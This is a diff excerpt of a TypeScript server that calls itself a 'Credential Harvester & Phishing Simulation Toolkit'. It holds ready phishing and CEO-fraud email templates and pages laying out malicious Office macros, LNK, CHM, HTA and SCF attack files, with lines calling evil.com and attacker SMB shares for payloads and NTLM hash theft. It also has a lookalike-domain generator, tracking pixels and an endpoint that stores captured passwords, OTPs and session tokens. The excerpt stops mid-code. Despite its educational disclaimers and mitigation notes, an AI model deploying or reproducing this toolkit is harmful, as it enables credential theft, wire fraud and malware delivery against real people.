+  1184→    id: 'password-expiry',
+  1185→    name: 'Password Expiry Notice',
+  1186→    subject: 'URGENT: Your password expires in 24 hours',
+  1187→    body: `<html>
+  1188→<body style="font-family:Arial,sans-serif;background:#f4f4f4;padding:20px;">
+  1189→<div style="max-width:600px;margin:0 auto;background:#fff;border-radius:8px;overflow:hidden;">
+  1190→<div style="background:#0078d4;padding:20px;text-align:center;">
+  1191→<h1 style="color:#fff;margin:0;">Security Alert</h1>
+  1192→</div>
+  1193→<div style="padding:30px;">
+  1194→<p>Dear User,</p>
+  1195→<p>Your password will expire in <strong>24 hours</strong>. To avoid service disruption, please update your password immediately.</p>
+  1196→<div style="background:#fff3cd;border:1px solid #ffc107;padding:15px;border-radius:4px;margin:20px 0;">
+  1197→<strong>Action Required:</strong> Click the button below to reset your password.
+  1198→</div>
+  1199→<div style="text-align:center;margin:30px 0;">
+  1200→<a href="{{PHISHING_LINK}}" style="background:#0078d4;color:#fff;padding:12px 30px;text-decoration:none;border-radius:4px;display:inline-block;">Reset Password Now</a>
+  1201→</div>
+  1202→<p style="color:#666;font-size:12px;">If you did not request this change, please contact IT support immediately.</p>
+  1203→</div>
+  1204→</div>
+  1205→</body>
+  1206→</html>`,
+  1207→    category: 'phishing'
+  1208→  },
+  1209→  {
+  1210→    id: 'invoice-payment',
+  1211→    name: 'Invoice Payment Request',
+  1212→    subject: 'Invoice #INV-RANDOM_ID - Payment Due',
+  1213→    body: `<html>
+  1214→<body style="font-family:Arial,sans-serif;background:#f4f4f4;padding:20px;">
+  1215→<div style="max-width:600px;margin:0 auto;background:#fff;border-radius:8px;overflow:hidden;">
+  1216→<div style="background:#28a745;padding:20px;text-align:center;">
+  1217→<h1 style="color:#fff;margin:0;">Invoice Notification</h1>
+  1218→</div>
+  1219→<div style="padding:30px;">
+  1220→<p>Hello,</p>
+  1221→<p>A new invoice has been generated for your account. Please review and process payment at your earliest convenience.</p>
+  1222→<table style="width:100%;border-collapse:collapse;margin:20px 0;">
+  1223→<tr style="background:#f8f9fa;"><td style="padding:12px;border:1px solid #dee2e6;"><strong>Invoice Number</strong></td><td style="padding:12px;border:1px solid #dee2e6;">#INV-RANDOM_ID</td></tr>
+  1224→<tr><td style="padding:12px;border:1px solid #dee2e6;"><strong>Amount Due</strong></td><td style="padding:12px;border:1px solid #dee2e6;">$2,847.50</td></tr>
+  1225→<tr style="background:#f8f9fa;"><td style="padding:12px;border:1px solid #dee2e6;"><strong>Due Date</strong></td><td style="padding:12px;border:1px solid #dee2e6;">Today</td></tr>
+  1226→</table>
+  1227→<div style="text-align:center;margin:30px 0;">
+  1228→<a href="{{PHISHING_LINK}}" style="background:#28a745;color:#fff;padding:12px 30px;text-decoration:none;border-radius:4px;display:inline-block;">View Invoice and Pay</a>
+  1229→</div>
+  1230→</div>
+  1231→</div>
+  1232→</body>
+  1233→</html>`,
+  1234→    category: 'business'
+  1235→  },
+  1236→  {
+  1237→    id: 'shared-document',
+  1238→    name: 'Shared Document Notification',
+  1239→    subject: 'SENDER_NAME shared a document with you',
+  1240→    body: `<html>
+  1241→<body style="font-family:Arial,sans-serif;background:#f4f4f4;padding:20px;">
+  1242→<div style="max-width:600px;margin:0 auto;background:#fff;border-radius:8px;overflow:hidden;">
+  1243→<div style="background:#4285f4;padding:20px;text-align:center;">
+  1244→<h1 style="color:#fff;margin:0;">Document Shared</h1>
+  1245→</div>
+  1246→<div style="padding:30px;">
+  1247→<p>Hi there,</p>
+  1248→<p><strong>SENDER_NAME</strong> has shared the following document with you:</p>
+  1249→<div style="background:#e8f0fe;border:1px solid #aecbfa;padding:20px;border-radius:8px;margin:20px 0;text-align:center;">
+  1250→<span style="font-size:48px;">📄</span><br>
+  1251→<strong>DOCUMENT_NAME.pdf</strong><br>
+  1252→<span style="color:#666;font-size:12px;">PDF Document • FILE_SIZE</span>
+  1253→</div>
+  1254→<div style="text-align:center;margin:30px 0;">
+  1255→<a href="{{PHISHING_LINK}}" style="background:#4285f4;color:#fff;padding:12px 30px;text-decoration:none;border-radius:4px;display:inline-block;">Open Document</a>
+  1256→</div>
+  1257→<p style="color:#666;font-size:12px;">This link will expire in 7 days.</p>
+  1258→</div>
+  1259→</div>
+  1260→</body>
+  1261→</html>`,
+  1262→    category: 'spear'
+  1263→  },
+  1264→  {
+  1265→    id: 'ceo-fraud',
+  1266→    name: 'CEO Fraud / Business Email Compromise',
+  1267→    subject: 'URGENT_SUBJECT - Need your help',
+  1268→    body: `<html>
+  1269→<body style="font-family:Arial,sans-serif;background:#f4f4f4;padding:20px;">
+  1270→<div style="max-width:600px;margin:0 auto;background:#fff;border-radius:8px;overflow:hidden;border:1px solid #dc3545;">
+  1271→<div style="background:#dc3545;padding:20px;">
+  1272→<h1 style="color:#fff;margin:0;font-size:18px;">CONFIDENTIAL - CEO DIRECTIVE</h1>
+  1273→</div>
+  1274→<div style="padding:30px;">
+  1275→<p>Hi TARGET_NAME,</p>
+  1276→<p>I need you to handle something urgent for me right now. I am currently in meetings all day and cannot do this myself.</p>
+  1277→<div style="background:#fff3cd;border-left:4px solid #ffc107;padding:15px;margin:20px 0;">
+  1278→<p style="margin:0;"><strong>I need you to process a wire transfer immediately:</strong></p>
+  1279→<ul style="margin:10px 0 0 20px;">
+  1280→<li>Amount: $AMOUNT_VALUE</li>
+  1281→<li>Recipient: VENDOR_NAME</li>
+  1282→<li>Account Details: See attached</li>
+  1283→</ul>
+  1284→</div>
+  1285→<p>Please confirm once done. Do not call me - just reply to this email.</p>
+  1286→<p>Thanks,<br><strong>CEO_NAME<br>CEO</strong></p>
+  1287→<div style="text-align:center;margin:30px 0;">
+  1288→<a href="{{PHISHING_LINK}}" style="background:#dc3545;color:#fff;padding:12px 30px;text-decoration:none;border-radius:4px;display:inline-block;">View Transfer Details</a>
+  1289→</div>
+  1290→</div>
+  1291→</div>
+  1292→</body>
+  1293→</html>`,
+  1294→    category: 'whaling'
+  1295→  },
+  1296→  {
+  1297→    id: 'it-maintenance',
+  1298→    name: 'IT Maintenance / System Update',
+  1299→    subject: 'Scheduled System Maintenance - Action Required',
+  1300→    body: `<html>
+  1301→<body style="font-family:Arial,sans-serif;background:#f4f4f4;padding:20px;">
+  1302→<div style="max-width:600px;margin:0 auto;background:#fff;border-radius:8px;overflow:hidden;">
+  1303→<div style="background:#6c757d;padding:20px;text-align:center;">
+  1304→<h1 style="color:#fff;margin:0;">IT Department Notice</h1>
+  1305→</div>
+  1306→<div style="padding:30px;">
+  1307→<p>Dear Employee,</p>
+  1308→<p>We will be performing critical system maintenance on <strong>MAINTENANCE_DATE</strong>. All users must complete the following steps before the maintenance window:</p>
+  1309→<ol style="margin:20px 0 20px 20px;line-height:2;">
+  1310→<li>Save all work and close applications</li>
+  1311→<li>Back up important files to the network drive</li>
+  1312→<li>Complete the maintenance acknowledgment form</li>
+  1313→</ol>
+  1314→<div style="background:#d4edda;border:1px solid #c3e6cb;padding:15px;border-radius:4px;margin:20px 0;">
+  1315→<strong>Step 3: Complete Acknowledgment Form</strong>
+  1316→</div>
+  1317→<div style="text-align:center;margin:30px 0;">
+  1318→<a href="{{PHISHING_LINK}}" style="background:#6c757d;color:#fff;padding:12px 30px;text-decoration:none;border-radius:4px;display:inline-block;">Complete Maintenance Form</a>
+  1319→</div>
+  1320→<p style="color:#666;font-size:12px;">If you have questions, contact the IT Help Desk at ext. 5555.</p>
+  1321→</div>
+  1322→</div>
+  1323→</body>
+  1324→</html>`,
+  1325→    category: 'phishing'
+  1326→  }
+  1327→];
+  1328→
+  1329→// ============================================================================
+  1330→// SOCIAL ENGINEERING DOCUMENT GENERATORS
+  1331→// ============================================================================
+  1332→
+  1333→function generateMaliciousExcel(): string {
+  1334→  return `<html>
+  1335→<head><title>Financial Report Q4.xlsx</title></head>
+  1336→<body>
+  1337→<h1 style="color:red;text-align:center;">EDUCATIONAL MALICIOUS DOCUMENT TEMPLATE</h1>
+  1338→<p>This demonstrates how malicious Excel documents are created for security training.</p>
+  1339→<pre>
+  1340→=== MALICIOUS EXCEL DOCUMENT STRUCTURE ===
+  1341→
+  1342→File: Quarterly_Financial_Report_2024.xlsm
+  1343→Type: Excel Macro-Enabled Workbook (.xlsm)
+  1344→
+  1345→--- VBA MACRO CODE (Auto_Open) ---
+  1346→Sub Auto_OnOpen()
+  1347→    On Error Resume Next
+  1348→    
+  1349→    Application.DisplayAlerts = False
+  1350→    Application.ScreenUpdating = False
+  1351→    
+  1352→    Dim shell As Object
+  1353→    Set shell = CreateObject("WScript.Shell")
+  1354→    
+  1355→    shell.Run "powershell -WindowStyle Hidden -Command ..." , 0, False
+  1356→    
+  1357→    MsgBox "This document contains unsupported features.", vbExclamation
+  1358→    
+  1359→End Sub
+  1360→
+  1361→--- OLE EMBEDDED OBJECT ---
+  1362→Object Type: Package
+  1363→Command: cmd.exe /c powershell.exe -enc [BASE64_PAYLOAD]
+  1364→
+  1365→--- DYNAMIC DATA EXCHANGE (DDE) ---
+  1366→Formula: =CMD|'/c calc.exe'!A1
+  1367→Alternative: =MSHTTP|'http://evil.com/payload'!A1
+  1368→
+  1369→=== DEFENSE STRATEGIES ===
+  1370→1. Disable macros by default (Block all without notification)
+  1371→2. Use Attack Surface Reduction (ASR) rules
+  1372→3. Implement Windows Defender Application Control (WDAC)
+  1373→4. Enable Protected View for files from Internet
+  1374→5. Educate users about macro dangers
+  1375→</pre>
+  1376→</body>
+  1377→</html>`;
+  1378→}
+  1379→
+  1380→function generateMaliciousWord(): string {
+  1381→  return `<html>
+  1382→<head><title>Malicious Word Template</title></head>
+  1383→<body>
+  1384→<h1 style="color:red;text-align:center;">EDUCATIONAL MALICIOUS WORD TEMPLATE</h1>
+  1385→<p>Demonstration of how weaponized Word documents are constructed.</p>
+  1386→<pre>
+  1387→=== MALICIOUS WORD DOCUMENT STRUCTURE ===
+  1388→
+  1389→File: Important_Notice_Urgent.docm
+  1390→Type: Word Macro-Enabled Document (.docm)
+  1391→
+  1392→--- VBA MACRO (Document_Open) ---
+  1393→Sub Document_Open()
+  1394→    If Not IsMacroEnabled Then Exit Sub
+  1395→    
+  1396→    Dim payload As String
+  1397→    payload = DecodeBase64("BASE64ENCODEDPAYLOAD")
+  1398→    ExecuteGlobal payload
+  1399→    
+  1400→End Sub
+  1401→
+  1402→Function DecodeBase64(s As String) As String
+  1403→    With CreateObject("MSXML2.DOMDocument")
+  1404→        .LoadXML "<data>" & s & "</data>"
+  1405→        DecodeBase64 = .ElementSibling.Text
+  1406→    End With
+  1407→End Function
+  1408→
+  1409→--- TEMPLATE INJECTION ---
+  1410→Template Path: \\\\attacker-server\\share\\normal.dotm
+  1411→Effect: Loads remote template with malicious macros on open
+  1412→
+  1413→--- EMBEDDED OBJECT EXPLOITS ---
+  1414→1. OLE2Link Object - Auto-executes on hover
+  1415→2. Moniker Object - Downloads external resources
+  1416→3. Equation Editor Exploit (CVE-2017-11882)
+  1417→
+  1418→=== DETECTION INDICATORS ===
+  1419→- Contains VBA macros with suspicious API calls
+  1420→- References WScript.Shell, Shell.Application
+  1421→- Uses base64 encoding/decoding
+  1422→- Template injection references
+  1423→- Embedded OLE objects with executable commands
+  1424→</pre>
+  1425→</body>
+  1426→</html>`;
+  1427→}
+  1428→
+  1429→function generateShortcutAttack(): string {
+  1430→  return `<html>
+  1431→<head><title>LNK Shortcut Attack Generator</title></head>
+  1432→<body>
+  1433→<h1 style="color:red;text-align:center;">WINDOWS SHORTCUT (.LNK) ATTACK VECTOR</h1>
+  1434→<pre>
+  1435→=== MALICIOUS LNK FILE STRUCTURE ===
+  1436→
+  1437→File: Documents.lnk
+  1438→Icon: Generic folder icon (deceptive)
+  1439→
+  1440→--- LINK TARGET FORMAT ---
+  1441→Target: \\\\192.168.1.100\\share\\icon.ico
+  1442→Arguments: (empty)
+  1443→Working Directory: %USERPROFILE%\\Documents
+  1444→
+  1445→--- ATTACK MECHANISM ---
+  1446→When user opens the shortcut:
+  1447→1. Windows attempts to load icon from UNC path
+  1448→2. SMB authentication request sent to attacker IP
+  1449→3. NTLMv1/v2 hash captured by responder/impacket
+  1450→4. Hash can be cracked offline or relayed
+  1451→
+  1452→--- ADVANCED LNK FEATURES ---
+  1453→- PowerShell command execution
+  1454→- DLL side-loading via icon path
+  1455→- Command obfuscation using environment variables
+  1456→- ExecutionPolicy bypass techniques
+  1457→
+  1458→=== EXAMPLE COMMANDS ===
+  1459→cmd.exe /c powershell -ep bypass -file \\\\attacker\\payload.ps1
+  1460→rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication ..."
+  1461→
+  1462→=== MITIGATION ===
+  1463→1. Block outbound SMB (ports 445/139) at perimeter
+  1464→2. Enable SMB signing requirement
+  1465→3. Use NTLM blocking policies
+  1466→4. Implement EPA (Extended Protection for Authentication)
+  1467→5. Monitor for unusual LNK file creation
+  1468→</pre>
+  1469→</body>
+  1470→</html>`;
+  1471→}
+  1472→
+  1473→function generateCHMExploit(): string {
+  1474→  return `<html>
+  1475→<head><title>CHM Help File Exploit</title></head>
+  1476→<body>
+  1477→<h1 style="color:red;text-align:center;">CHM COMPILED HTML HELP FILE EXPLOIT</h1>
+  1478→<pre>
+  1479→=== MALICIOUS CHM FILE STRUCTURE ===
+  1480→
+  1481→File: User_Manual.chm
+  1482→Appearance: Legitimate help documentation
+  1483→
+  1484→--- INTERNAL STRUCTURE ---
+  1485→[OPTIONS]
+  1486→Compiled file=User_Manual.chm
+  1487→Contents file=contents.hhc
+  1488→Default topic=start.htm
+  1489→
+  1490→[FILES]
+  1491→start.htm
+  1492→images/logo.gif
+  1493→payload.htm
+  1494→
+  1495→--- PAYLOAD.HTM (EXECUTION VECTOR) ---
+  1496→&lt;HTML&gt;
+  1497→&lt;OBJECT id=x classid="clsid:adb880a6-d8ff-11cf-9377-00aa003b7a11"&gt;
+  1498→&lt;PARAM name="Command" value="ShortCut"&gt;
+  1499→&lt;PARAM name="Button" value="Text:Click Here"&gt;
+  1500→&lt;PARAM name="Item1" value=",cmd.exe,/c powershell -enc PAYLOAD"&gt;
+  1501→&lt;/OBJECT&gt;
+  1502→&lt;/HTML&gt;
+  1503→
+  1504→--- ALTERNATIVE EXECUTION METHODS ---
+  1505→1. hhctrl.ocx ActiveX control abuse
+  1506→2. JavaScript execution within CHM context
+  1507→3. ms-its protocol handler exploitation
+  1508→4. HTML Application (.hta) embedding
+  1509→
+  1510→=== WHY CHM IS DANGEROUS ===
+  1511→- Executed with local zone privileges
+  1512→- No security warnings displayed
+  1513→- Can execute arbitrary commands
+  1514→- Often whitelisted by antivirus
+  1515→- Appears as legitimate documentation
+  1516→
+  1517→=== DETECTION ===
+  1518→- Unusual CHM files in email attachments
+  1519→- CHM files containing executable references
+  1520→- Network connections from hh.exe process
+  1521→</pre>
+  1522→</body>
+  1523→</html>`;
+  1524→}
+  1525→
+  1526→function generateHTAAttack(): string {
+  1527→  return `<html>
+  1528→<head><title>HTML Application (HTA) Attack</title></head>
+  1529→<body>
+  1530→<h1 style="color:red;text-align:center;">HTA (HTML APPLICATION) ATTACK FILE</h1>
+  1531→<pre>
+  1532→=== MALICIOUS HTA FILE STRUCTURE ===
+  1533→
+  1534→File: Invoice.hta
+  1535→Extension: .hta (HTML Application)
+  1536→
+  1537→--- HTA HEADER PROPERTIES ---
+  1538→&lt;html&gt;
+  1539→&lt;head&gt;
+  1540→&lt;title&gt;Invoice Viewer&lt;/title&gt;
+  1541→&lt;HTA:APPLICATION
+  1542→  ID="InvoiceApp"
+  1543→  APPLICATIONNAME="InvoiceViewer"
+  1544→  BORDER="thin"
+  1545→  CAPTION="yes"
+  1546→  ICON="invoice.ico"
+  1547→  SHOWINTASKBAR="no"
+  1548→  SINGLEINSTANCE="yes"
+  1549→  SYSMENU="yes"
+  1550→  WINDOWSTATE="minimize"
+  1551→/&gt;
+  1552→&lt;/head&gt;
+  1553→
+  1554→--- PAYLOAD EXECUTION ---
+  1555→&lt;script language="VBScript"&gt;
+  1556→  Self.Close
+  1557→  
+  1558→  Dim objShell : Set objShell = CreateObject("WScript.Shell")
+  1559→  objShell.Run "powershell -windowstyle hidden -ExecutionPolicy Bypass -File \\server\\share\\ps.ps1", 0
+  1560→  
+  1561→  ExecuteGlobal CreateObject("Scripting.FileSystemObject")_
+  1562→    .OpenTextFile("\\server\\share\\code.vbs").ReadAll
+  1563→&lt;/script&gt;
+  1564→&lt;/html&gt;
+  1565→
+  1566→=== HTA ADVANTAGES FOR ATTACKERS ===
+  1567→1. Full local system privileges
+  1568→2. No browser sandbox restrictions
+  1569→3. Can execute any command
+  1570→4. Access to filesystem, registry, network
+  1571→5. No security warnings (unlike VBS/JS)
+  1572→
+  1573→=== DELIVERY METHODS ===
+  1574→- Email attachment (double-click to view)
+  1575→- Downloaded from malicious URL
+  1576→- Embedded in Office documents
+  1577→- Served via exploit kit
+  1578→
+  1579→=== DEFENSE ===
+  1580→1. Block .hta file execution via AppLocker
+  1581→2. Configure SRP/AppLocker rules
+  1582→3. Monitor mshta.exe executions
+  1583→4. Email gateway filtering for .hta attachments
+  1584→</pre>
+  1585→</body>
+  1586→</html>`;
+  1587→}
+  1588→
+  1589→function generateSCFAttack(): string {
+  1590→  return `<html>
+  1591→<head><title>SCF File SMB Attack</title></head>
+  1592→<body>
+  1593→<h1 style="color:red;text-align:center;">SCF (WINDOWS EXPLORER COMMAND) ATTACK</h1>
+  1594→<pre>
+  1595→=== MALICIOUS SCF FILE STRUCTURE ===
+  1596→
+  1597→File: @Desktop.ini (or desktop.ini)
+  1598→Location: USB drive root, network share
+  1599→
+  1600→--- SCF FILE CONTENTS ---
+  1601→[ShellClassInfo]
+  1602→IconResource=\\\\ATTACKER_IP\\share\\icon.dll,0
+  1603→[ExtShellFolderViews]
+  1604→{5984FFE0-28D4-11CF-AE66-08002B2E1262}={5984FFE0-28D4-11CF-AE66-08002B2E1262}
+  1605→
+  1606→--- ATTACK MECHANISM ---
+  1607→1. SCF file placed on USB drive or share
+  1608→2. When Explorer reads directory contents
+  1609→3. Icon resource triggers SMB connection
+  1610→4. NTLM hash sent to attacker IP
+  1611→5. Attacker captures hash with Responder
+  1612→
+  1613→=== VARIATIONS ===
+  1614→- IconResource pointing to attacker server
+  1615→- Logo pointing to attacker server
+  1616→- Any property referencing UNC path
+  1617→
+  1618→=== USE CASES ===
+  1619→1. USB drop attacks (physical security)
+  1620→2. Network share compromise
+  1621→3. Lateral movement preparation
+  1622→4. Credential harvesting from workstations
+  1623→
+  1624→=== MITIGATION ===
+  1625→1. Block outbound SMB at firewall
+  1626→2. Require SMB signing
+  1627→3. Disable automatic icon resolution
+  1628→4. Use host-based firewalls
+  1629→5. Monitor for SCF files in unusual locations
+  1630→</pre>
+  1631→</body>
+  1632→</html>`;
+  1633→}
+  1634→
+  1635→// ============================================================================
+  1636→// DOMAIN LOOKALIKE GENERATOR
+  1637→// ============================================================================
+  1638→
+  1639→function generateLookalikeDomains(domain: string): string[] {
+  1640→  const lookalikes: string[] = [];
+  1641→  const tld = domain.split('.').pop() || 'com';
+  1642→  const main = domain.replace('.' + tld, '');
+  1643→  
+  1644→  // Homoglyph substitutions
+  1645→  const homoglyphs: Record<string, string[]> = {
+  1646→    'a': ['à', 'á', 'â', 'ã', 'ä', 'å'],
+  1647→    'e': ['è', 'é', 'ê', 'ë'],
+  1648→    'i': ['ì', 'í', 'î', 'ï'],
+  1649→    'o': ['ò', 'ó', 'ô', 'õ', 'ö'],
+  1650→    'p': ['р'],
+  1651→    'c': ['ç'],
+  1652→    'y': ['ý']
+  1653→  };
+  1654→  
+  1655→  // Generate homoglyph variants
+  1656→  for (let i = 0; i < main.length; i++) {
+  1657→    const char = main[i].toLowerCase();
+  1658→    if (homoglyphs[char]) {
+  1659→      for (const substitute of homoglyphs[char]) {
+  1660→        lookalikes.push(main.slice(0, i) + substitute + main.slice(i + 1) + '.' + tld);
+  1661→      }
+  1662→    }
+  1663→  }
+  1664→  
+  1665→  // Common typosquatting patterns
+  1666→  const prefixes = ['', 'my-', 'the-', 'login-', 'account-', 'secure-', 'www-'];
+  1667→  const suffixes = ['-login', '-account', '-secure', '-auth', '-verify', '-update'];
+  1668→  
+  1669→  for (const prefix of prefixes.slice(0, 3)) {
+  1670→    lookalikes.push(prefix + main + '.' + tld);
+  1671→  }
+  1672→  
+  1673→  for (const suffix of suffixes.slice(0, 3)) {
+  1674→    lookalikes.push(main + suffix + '.' + tld);
+  1675→  }
+  1676→  
+  1677→  // TLD variations
+  1678→  const altTlds = ['net', 'org', 'co', 'io', 'xyz', 'app', 'dev', 'online', 'live', 'tech'];
+  1679→  for (const altTld of altTlds.slice(0, 5)) {
+  1680→    lookalikes.push(main + '.' + altTld);
+  1681→  }
+  1682→  
+  1683→  return [...new Set(lookalikes)].slice(0, 20);
+  1684→}
+  1685→
+  1686→// ============================================================================
+  1687→// TRACKING PIXEL GENERATOR
+  1688→// ============================================================================
+  1689→
+  1690→function generateTrackingPixel(campaignId: string, targetEmail?: string): string {
+  1691→  const trackId = uuidv4();
+  1692→  
+  1693→  return `
+  1694→<!-- Tracking Pixel - Educational Purpose -->
+  1695→<img src="/api/track?campaign=${campaignId}&track_id=${trackId}&type=open${targetEmail ? '&target=' + encodeURIComponent(targetEmail) : ''}" 
+  1696→     width="1" height="1" alt="" style="display:none;" />
+  1697→`;
+  1698→}
+  1699→
+  1700→// ============================================================================
+  1701→// SCREENSHOT CAPTURE SCRIPT
+  1702→// ============================================================================
+  1703→
+  1704→function getScreenshotCaptureScript(): string {
+  1705→  return `
+  1706→// Canvas-based screenshot capture (Educational Demonstration)
+  1707→function captureScreenshot() {
+  1708→  try {
+  1709→    const canvas = document.createElement('canvas');
+  1710→    canvas.width = window.innerWidth;
+  1711→    canvas.height = window.innerHeight;
+  1712→    const ctx = canvas.getContext('2d');
+  1713→    
+  1714→    const imageData = canvas.toDataURL('image/png');
+  1715→    
+  1716→    fetch('/api/screenshot', {
+  1717→      method: 'POST',
+  1718→      headers: { 'Content-Type': 'application/json' },
+  1719→      body: JSON.stringify({
+  1720→        image: imageData.substring(0, 100) + '...[TRIMMED]',
+  1721→        timestamp: new Date().toISOString()
+  1722→      })
+  1723→    });
+  1724→    
+  1725→    return true;
+  1726→  } catch(e) {
+  1727→    console.error('Screenshot failed:', e);
+  1728→    return false;
+  1729→  }
+  1730→}
+  1731→`;
+  1732→}
+  1733→
+  1734→// ============================================================================
+  1735→// API ROUTES
+  1736→// ============================================================================
+  1737→
+  1738→// Root endpoint - Service info
+  1739→app.get('/', (c) => c.json({
+  1740→  name: 'Credential Harvester & Phishing Simulation Toolkit',
+  1741→  version: '1.0.0',
+  1742→  purpose: 'Educational Security Testing Tool',
+  1743→  warning: 'AUTHORIZED USE ONLY - UNAUTHORIZED USE IS ILLEGAL',
+  1744→  endpoints: {
+  1745→    templates: '/templates/list, /templates/:id',
+  1746→    campaigns: '/campaign/create, /campaign/:id/stats',
+  1747→    credentials: '/credentials/captured',
+  1748→    utilities: '/link/generate, /domains/lookalike, /document/generate',
+  1749→    reporting: '/report/:campaignId'
+  1750→  },
+  1751→  disclaimer: 'WARNING: This tool is for AUTHORIZED security testing only'
+  1752→}));
+  1753→
+  1754→// List all phishing templates
+  1755→app.get('/templates/list', (c) => c.json({
+  1756→  count: phishingTemplates.length,
+  1757→  templates: phishingTemplates.map(t => ({
+  1758→    id: t.id,
+  1759→    name: t.name,
+  1760→    category: t.category,
+  1761→    difficulty: t.difficulty,
+  1762→    description: t.description,
+  1763→    warning: t.warning
+  1764→  }))
+  1765→}));
+  1766→
+  1767→// Get specific template details
+  1768→app.get('/templates/:id', (c) => {
+  1769→  const id = c.req.param('id');
+  1770→  const template = phishingTemplates.find(t => t.id === id);
+  1771→  
+  1772→  if (!template) {
+  1773→    return c.json({ error: 'Template not found' }, 404);
+  1774→  }
+  1775→  
+  1776→  return c.json(template);
+  1777→});
+  1778→
+  1779→// Serve template preview
+  1780→app.get('/preview/:id', (c) => {
+  1781→  const id = c.req.param('id');
+  1782→  const template = phishingTemplates.find(t => t.id === id);
+  1783→  
+  1784→  if (!template) {
+  1785→    return c.json({ error: 'Template not found' }, 404);
+  1786→  }
+  1787→  
+  1788→  return c.html(template.html);
+  1789→});
+  1790→
+  1791→// Create custom template
+  1792→app.post('/templates/create', async (c) => {
+  1793→  const body = await c.req.json();
+  1794→  
+  1795→  const newTemplate = {
+  1796→    id: 'custom-' + uuidv4().slice(0, 8),
+  1797→    name: body.name || 'Custom Template',
+  1798→    category: body.category || 'custom',
+  1799→    difficulty: body.difficulty || 'custom',
+  1800→    description: body.description || 'User-created template',
+  1801→    warning: 'Custom template - verify before use',
+  1802→    html: body.html || '<html><body>Empty template</body></html>'
+  1803→  };
+  1804→  
+  1805→  phishingTemplates.push(newTemplate);
+  1806→  
+  1807→  return c.json({
+  1808→    success: true,
+  1809→    message: 'Template created successfully',
+  1810→    template: newTemplate
+  1811→  });
+  1812→});
+  1813→
+  1814→// Credential capture endpoint (receives stolen creds)
+  1815→app.post('/api/capture', async (c) => {
+  1816→  const body = await c.req.json();
+  1817→  
+  1818→  const credential: CapturedCredential = {
+  1819→    id: uuidv4(),
+  1820→    timestamp: body.timestamp || new Date().toISOString(),
+  1821→    templateId: body.templateId || 'unknown',
+  1822→    campaignId: body.campaignId,
+  1823→    username: body.username || '',
+  1824→    password: body.password || '',
+  1825→    otp: body.otp,
+  1826→    ipAddress: c.req.header('x-forwarded-for') || 'unknown',
+  1827→    userAgent: body.userAgent || c.req.header('user-agent') || 'unknown',
+  1828→    sessionToken: body.sessionToken,
+  1829→    screenshot: body.screenshot
+  1830→  };
+  1831→  
+  1832→  capturedCredentials.push(credential);
+  1833→  
+  1834→  console.log('[CAPTURE] ' + new Date().toISOString() + ' - Template: ' + credential.templateId + ', User: ' + credential.username);
+  1835→  
+  1836→  return c.json({
+  1837→    success: true,
+  1838→    message: 'Credential logged (educational)',
+  1839→    id: credential.id
+  1840→  });
+  1841→});
+  1842→
+  1843→// View captured credentials (simulation)
+  1844→app.get('/credentials/captured', (c) => c.json({
+  1845→  warning: 'This is an educational simulation - no real credentials were compromised',
+  1846→  total_captured: capturedCredentials.length,
+  1847→  credentials: capturedCredentials.map(cred => ({
+  1848→    id: cred.id,
+  1849→    timestamp: cred.timestamp,
+  1850→    templateId: cred.templateId,
+  1851→    username_masked: cred.username ? cred.username[0] + '***' : '',
+  1852→    password_length: cred.password?.length || 0,
+  1853→    has_otp: !!cred.otp,
+  1854→    ip_address: cred.ipAddress.replace(/\.\d+$/, '.***')
+  1855→  }))
+  1856→}));
+  1857→
+  1858→// Create campaign
+  1859→app.post('/campaign/create', async (c) => {
+  1860→  const body = await c.req.json();
+  1861→  
+  1862→  const campaign: Campaign = {
+  1863→    id: uuidv4(),
+  1864→    name: body.name || 'New Campaign',
+  1865→    description: body.description || '',
+  1866→    templateId: body.templateId,
+  1867→    status: 'draft',
+  1868→    targets: body.targets || [],
+  1869→    createdAt: new Date().toISOString(),
+  1870→    stats: {
+  1871→      emailsSent: 0,
+  1872→      emailsOpened: 0,
+  1873→      linksClicked: 0,
+  1874→      credentialsSubmitted: 0
+  1875→    }
+  1876→  };
+  1877→  
+  1878→  campaigns.push(campaign);
+  1879→  
+  1880→  return c.json({
+  1881→    success: true,
+  1882→    campaign
+  1883→  });
+  1884→});
+  1885→
+  1886→// Launch campaign
+  1887→app.post('/campaign/launch', async (c) => {
+  1888→  const body = await c.req.json();
+  1889→  const campaign = campaigns.find(camp => camp.id === body.campaignId);
+  1890→  
+  1891→  if (!campaign) {
+  1892→    return c.json({ error: 'Campaign not found' }, 404);
+  1893→  }
+  1894→  
+  1895→  campaign.status = 'active';
+  1896→  campaign.launchedAt = new Date().toISOString();
+  1897→  campaign.stats.emailsSent = campaign.targets.length;
+  1898→  
+  1899→  return c.json({
+  1900→    success: true,
+  1901→    message: 'Campaign launched successfully',
+  1902→    campaignId: campaign.id,
+  1903→    targetsCount: campaign.targets.length
+  1904→  });
+  1905→});
+  1906→
+  1907→// Get campaign statistics
+  1908→app.get('/campaign/:id/stats', (c) => {
+  1909→  const id = c.req.param('id');
+  1910→  const campaign = campaigns.find(camp => camp.id === id);
+  1911→  
+  1912→  if (!campaign) {
+  1913→    return c.json({ error: 'Campaign not found' }, 404);
+  1914→  }
+  1915→  
+  1916→  // Calculate actual stats from events
+  1917→  const campaignEvents = trackingEvents.filter(e => e.campaignId === id);
+  1918→  campaign.stats.emailsOpened = campaignEvents.filter(e => e.type === 'open').length;
+  1919→  campaign.stats.linksClicked = campaignEvents.filter(e => e.type === 'click').length;
+  1920→  campaign.stats.credentialsSubmitted = campaignEvents.filter(e => e.type === 'submit').length;
+  1921→  
+  1922→  return c.json({
+  1923→    campaignId: campaign.id,
+  1924→    name: campaign.name,
+  1925→    status: campaign.status,
+  1926→    createdAt: campaign.createdAt,
+  1927→    launchedAt: campaign.launchedAt,
+  1928→    stats: campaign.stats,
+  1929→    timeline: campaignEvents.slice(-20).map(e => ({
+  1930→      time: e.timestamp,
+  1931→      event: e.type,
+  1932→      target: e.targetEmail
+  1933→    }))
+  1934→  });
+  1935→});
+  1936→
+  1937→// Generate tracking link
+  1938→app.post('/link/generate', async (c) => {
+  1939→  const body = await c.req.json();
+  1940→  
+  1941→  const trackId = uuidv4();
+  1942→  const baseUrl = c.req.header('host') || 'localhost:' + String(PORT);
+  1943→  
+  1944→  const trackingUrl = '/redirect/' + (body.templateId || 'generic') + '?campaign=' + (body.campaignId || '') + '&track=' + trackId;
+  1945→  
+  1946→  return c.json({
+  1947→    success: true,
+  1948→    trackingUrl,
+  1949→    fullUrl: 'http://' + baseUrl + trackingUrl,
+  1950→    trackId,
+  1951→    options: {
